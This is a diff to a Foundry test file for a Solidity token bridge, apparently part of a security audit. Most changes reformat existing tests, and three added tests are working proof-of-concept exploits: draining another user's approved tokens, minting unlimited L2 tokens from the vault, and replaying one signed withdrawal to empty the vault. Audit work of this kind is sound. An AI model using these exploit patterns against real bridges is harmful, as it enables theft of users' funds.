@@ -1,14 +1,14 @@
 // SPDX-License-Identifier: MIT
 pragma solidity 0.8.20;
 
-import { Test, console2 } from "forge-std/Test.sol";
-import { ECDSA } from "openzeppelin/contracts/utils/cryptography/ECDSA.sol";
-import { MessageHashUtils } from "openzeppelin/contracts/utils/cryptography/MessageHashUtils.sol";
-import { Ownable } from "openzeppelin/contracts/access/Ownable.sol";
-import { Pausable } from "@openzeppelin/contracts/utils/Pausable.sol";
-import { L1BossBridge, L1Vault } from "../src/L1BossBridge.sol";
-import { IERC20 } from "openzeppelin/contracts/interfaces/IERC20.sol";
-import { L1Token } from "../src/L1Token.sol";
+import {Test, console2} from "forge-std/Test.sol";
+import {ECDSA} from "openzeppelin/contracts/utils/cryptography/ECDSA.sol";
+import {MessageHashUtils} from "openzeppelin/contracts/utils/cryptography/MessageHashUtils.sol";
+import {Ownable} from "openzeppelin/contracts/access/Ownable.sol";
+import {Pausable} from "@openzeppelin/contracts/utils/Pausable.sol";
+import {L1BossBridge, L1Vault} from "../src/L1BossBridge.sol";
+import {IERC20} from "openzeppelin/contracts/interfaces/IERC20.sol";
+import {L1Token} from "../src/L1Token.sol";
 
 contract L1BossBridgeTest is Test {
     event Deposit(address from, address to, uint256 amount);
@@ -55,7 +55,10 @@ contract L1BossBridgeTest is Test {
     }
 
     function testVaultInfiniteAllowanceToBridge() public {
-        assertEq(token.allowance(address(vault), address(tokenBridge)), type(uint256).max);
+        assertEq(
+            token.allowance(address(vault), address(tokenBridge)),
+            type(uint256).max
+        );
     }
 
     function testOnlyOwnerCanPauseBridge() public {
@@ -65,7 +68,12 @@ contract L1BossBridgeTest is Test {
     }
 
     function testNonOwnerCannotPauseBridge() public {
-        vm.expectRevert(abi.encodeWithSelector(Ownable.OwnableUnauthorizedAccount.selector, address(this)));
+        vm.expectRevert(
+            abi.encodeWithSelector(
+                Ownable.OwnableUnauthorizedAccount.selector,
+                address(this)
+            )
+        );
         tokenBridge.pause();
     }
 
@@ -84,7 +92,12 @@ contract L1BossBridgeTest is Test {
         tokenBridge.pause();
         assertTrue(tokenBridge.paused());
 
-        vm.expectRevert(abi.encodeWithSelector(Ownable.OwnableUnauthorizedAccount.selector, address(this)));
+        vm.expectRevert(
+            abi.encodeWithSelector(
+                Ownable.OwnableUnauthorizedAccount.selector,
+                address(this)
+            )
+        );
         tokenBridge.unpause();
     }
 
@@ -93,7 +106,12 @@ contract L1BossBridgeTest is Test {
     }
 
     function testNonOwnerCannotAddSigner() public {
-        vm.expectRevert(abi.encodeWithSelector(Ownable.OwnableUnauthorizedAccount.selector, address(this)));
+        vm.expectRevert(
+            abi.encodeWithSelector(
+                Ownable.OwnableUnauthorizedAccount.selector,
+                address(this)
+            )
+        );
         tokenBridge.setSigner(operator.addr, true);
     }
 
@@ -130,7 +148,9 @@ contract L1BossBridgeTest is Test {
         deal(address(token), user, amount);
         token.approve(address(tokenBridge), amount);
 
-        vm.expectRevert(L1BossBridge.L1BossBridge__DepositLimitReached.selector);
+        vm.expectRevert(
+            L1BossBridge.L1BossBridge__DepositLimitReached.selector
+        );
         tokenBridge.depositTokensToL2(user, userInL2, amount);
         vm.stopPrank();
     }
@@ -144,9 +164,15 @@ contract L1BossBridgeTest is Test {
         tokenBridge.depositTokensToL2(user, userInL2, depositAmount);
 
         assertEq(token.balanceOf(address(vault)), depositAmount);
-        assertEq(token.balanceOf(address(user)), userInitialBalance - depositAmount);
+        assertEq(
+            token.balanceOf(address(user)),
+            userInitialBalance - depositAmount
+        );
 
-        (uint8 v, bytes32 r, bytes32 s) = _signMessage(_getTokenWithdrawalMessage(user, depositAmount), operator.key);
+        (uint8 v, bytes32 r, bytes32 s) = _signMessage(
+            _getTokenWithdrawalMessage(user, depositAmount),
+            operator.key
+        );
         tokenBridge.withdrawTokensToL1(user, depositAmount, v, r, s);
 
         assertEq(token.balanceOf(address(user)), userInitialBalance);
@@ -162,10 +188,15 @@ contract L1BossBridgeTest is Test {
         tokenBridge.depositTokensToL2(user, userInL2, depositAmount);
 
         assertEq(token.balanceOf(address(vault)), depositAmount);
-        assertEq(token.balanceOf(address(user)), userInitialBalance - depositAmount);
+        assertEq(
+            token.balanceOf(address(user)),
+            userInitialBalance - depositAmount
+        );
 
-        (uint8 v, bytes32 r, bytes32 s) =
-            _signMessage(_getTokenWithdrawalMessage(user, depositAmount), makeAccount("unknownOperator").key);
+        (uint8 v, bytes32 r, bytes32 s) = _signMessage(
+            _getTokenWithdrawalMessage(user, depositAmount),
+            makeAccount("unknownOperator").key
+        );
 
         vm.expectRevert(L1BossBridge.L1BossBridge__Unauthorized.selector);
         tokenBridge.withdrawTokensToL1(user, depositAmount, v, r, s);
@@ -192,7 +223,10 @@ contract L1BossBridgeTest is Test {
         token.approve(address(tokenBridge), depositAmount);
         tokenBridge.depositTokensToL2(user, userInL2, depositAmount);
 
-        (uint8 v, bytes32 r, bytes32 s) = _signMessage(_getTokenWithdrawalMessage(user, depositAmount), operator.key);
+        (uint8 v, bytes32 r, bytes32 s) = _signMessage(
+            _getTokenWithdrawalMessage(user, depositAmount),
+            operator.key
+        );
         vm.startPrank(tokenBridge.owner());
         tokenBridge.pause();
 
@@ -200,12 +234,19 @@ contract L1BossBridgeTest is Test {
         tokenBridge.withdrawTokensToL1(user, depositAmount, v, r, s);
     }
 
-    function _getTokenWithdrawalMessage(address recipient, uint256 amount) private view returns (bytes memory) {
-        return abi.encode(
-            address(token), // target
-            0, // value
-            abi.encodeCall(IERC20.transferFrom, (address(vault), recipient, amount)) // data
-        );
+    function _getTokenWithdrawalMessage(
+        address recipient,
+        uint256 amount
+    ) private view returns (bytes memory) {
+        return
+            abi.encode(
+                address(token), // target
+                0, // value
+                abi.encodeCall(
+                    IERC20.transferFrom,
+                    (address(vault), recipient, amount)
+                ) // data
+            );
     }
 
     /**
@@ -216,11 +257,128 @@ contract L1BossBridgeTest is Test {
     function _signMessage(
         bytes memory message,
         uint256 privateKey
-    )
-        private
-        pure
-        returns (uint8 v, bytes32 r, bytes32 s)
-    {
-        return vm.sign(privateKey, MessageHashUtils.toEthSignedMessageHash(keccak256(message)));
+    ) private pure returns (uint8 v, bytes32 r, bytes32 s) {
+        return
+            vm.sign(
+                privateKey,
+                MessageHashUtils.toEthSignedMessageHash(keccak256(message))
+            );
+    }
+
+    /**
+     * @notice Proves that any address can deposit another user's approved tokens and have them minted to itself on L2.
+     * @dev The victim approves the bridge, then the attacker calls `depositTokensToL2` with `from = user` and
+     *      `l2Recipient = attacker`. The tokens leave the user and land in the vault, and the `Deposit` event credits
+     *      the attacker on L2, because the bridge never checks that `from == msg.sender`.
+     */
+    function test_CanExploitFundsOfOtherUsers_AUDIT() public {
+        vm.prank(user);
+        token.approve(address(tokenBridge), type(uint256).max);
+        uint256 depositAmount = token.balanceOf(user);
+
+        address attacker = makeAddr("attacker");
+        vm.startPrank(attacker);
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(user, attacker, depositAmount);
+
+        tokenBridge.depositTokensToL2(user, attacker, depositAmount);
+
+        assertEq(token.balanceOf(user), 0);
+        assertEq(token.balanceOf(address(vault)), depositAmount);
+        vm.stopPrank();
+    }
+
+    /**
+     * @notice Proves that the vault's own tokens can be "deposited" by anyone, minting unlimited tokens on L2.
+     * @dev The vault approved the bridge in its constructor, so `from = address(vault)` passes the allowance check.
+     *      `transferFrom(vault, vault, amount)` is a self-transfer, so no tokens move, but the `Deposit` event still
+     *      fires: repeating the call mints `vaultBalance` to the attacker on L2 every single time.
+     */
+    function test_InfiniteMintFromVault_AUDIT() public {
+        address attacker = makeAddr("attacker");
+        uint256 vaultBalance = 500 ether;
+
+        deal(address(token), address(vault), vaultBalance);
+        vm.startPrank(attacker);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(address(vault), attacker, vaultBalance);
+        tokenBridge.depositTokensToL2(address(vault), attacker, vaultBalance);
+
+        vm.stopPrank();
+    }
+
+    /**
+     * @notice Proves that a single signed withdrawal can be replayed to drain the whole vault.
+     * @dev The operator signs one `transferFrom(vault, attacker, amount)` message, and nothing marks that signature
+     *      as used, so the same `v, r, s` is submitted in a loop until the vault is empty and the attacker keeps it all.
+     */
+    function test_SignatureReplayAttack_AUDIT() public {
+        uint256 vaultInitialbalance = 1000e18;
+        uint256 attackerInitialBalance = 100e18;
+        address attacker = makeAddr("attacker");
+
+        deal(address(token), address(vault), vaultInitialbalance);
+        deal(address(token), attacker, attackerInitialBalance);
+
+        // An attacker deposits tokens to L2
+        vm.startPrank(attacker);
+        token.approve(address(tokenBridge), type(uint256).max);
+        tokenBridge.depositTokensToL2(
+            attacker,
+            attacker,
+            attackerInitialBalance
+        );
+
+        // Signer/Operator is going to sign the withdrawal
+        bytes memory message = abi.encode(
+            address(token),
+            0,
+            abi.encodeCall(
+                IERC20.transferFrom,
+                (address(vault), attacker, attackerInitialBalance)
+            )
+        );
+
+        // the operator signs once; vm.sign splits that signature into the v, r, s parts the bridge expects
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(
+            operator.key,
+            MessageHashUtils.toEthSignedMessageHash(keccak256(message))
+        );
+
+        while (token.balanceOf(address(vault)) > 0) {
+            tokenBridge.withdrawTokensToL1(
+                attacker,
+                attackerInitialBalance,
+                v,
+                r,
+                s
+            );
+        }
+        assertEq(
+            token.balanceOf(attacker),
+            attackerInitialBalance + vaultInitialbalance
+        );
+        assertEq(token.balanceOf(address(vault)), 0);
     }
 }
